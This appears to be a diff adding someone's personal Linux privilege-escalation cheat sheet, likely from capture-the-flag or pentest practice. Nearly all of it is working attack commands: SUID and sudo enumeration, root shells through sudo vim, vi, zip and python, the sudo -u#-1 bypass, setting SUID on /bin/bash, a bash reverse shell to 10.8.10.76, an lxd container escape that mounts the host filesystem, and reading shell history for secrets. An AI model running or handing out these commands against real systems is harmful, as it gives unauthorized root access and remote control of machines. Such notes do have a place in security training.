@@ -1,0 +1,77 @@
+id
+	>adm can read logs
+	>docker root access
+
+when u need terminal
+/usr/bin/script -qc /bin/bash /dev/null
+
+https://github.com/peass-ng/PEASS-ng/tree/master/linPEAS
+
+
+"/usr/local/bin/suid-env" refers to an executable file located in /usr/local/bin/
+
+SUID executable is vulnerable to shared object injection.
+	/usr/local/bin/suid-so
+	after that
+		strace /usr/local/bin/suid-so 2>&1 | grep -iE "open|access|no such file"
+
+Root Files check
+	sudo -l
+	find / -user root -perm /4000
+	find / -perm -u=s -type f 2>/dev/null
+	find / -type f -a \( -perm -u+s -o -perm -g+s \) -exec ls -l {} \; 2> /dev/null
+
+
+---If doesnt work replace python=python3---
+python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
+python -c 'import os; os.execl("/bin/sh", "sh")'
+python -c "import pty;pty.spawn('/bin/bash')"
+
+if we can find python file in with sudo permission(editable)
+	edit and get reverse shell
+if we can find python file in with sudo permission(non-editable)
+	check libary can be edit
+	add rev shell and get permission
+	
+
+
+sudo vim -c ':!/bin/sh'
+sudo -u#-1 /bin/bash
+chmod +s /bin/bash
+	bash -p
+	
+if find vi with txt 
+	sudo -u#-1 /path/vi /path/.txt 
+	:
+	!/bin/bash or !/bin/sh
+
+if you find zip path with SU
+    TF=$(mktemp -u)
+    sudo zip $TF /etc/hosts -T -TT 'sh #'
+
+
+if you find bash file
+    bash -i >& /dev/tcp/10.8.10.76/8080 0>&1
+
+if you find screen 4.5.0
+	https://www.exploit-db.com/exploits/41154
+	run in /tmp with chmod +x
+
+
+lxd Priviliage Escalation
+git clone https://github.com/saghul/lxd-alpine-builder.git
+cd lxd-alpine-builder.git
+sudo ./build-alpine 
+    sudo python3 -m http.server  80
+Server Side Command 
+    wget 10.6.0.188/alpine-v3.19-x86_64-20240304_1200.tar.gz
+    lxd init
+    lxc image import ./alpine-v3.19-x86_64-20240304_1200.tar.gz  --alias privesc
+    lxc image lis
+    lxc init privesc privesc-container -c security.privileged=true
+    lxc config device add privesc-container mydevice disk source=/ path=/mnt/root recursive=true
+    lxc start privesc-container
+    lxc exec privesc-container /bin/sh
+
+-------------------------------Check This if u dont have any clue-------------------------------
+	cat ~/.*history | less
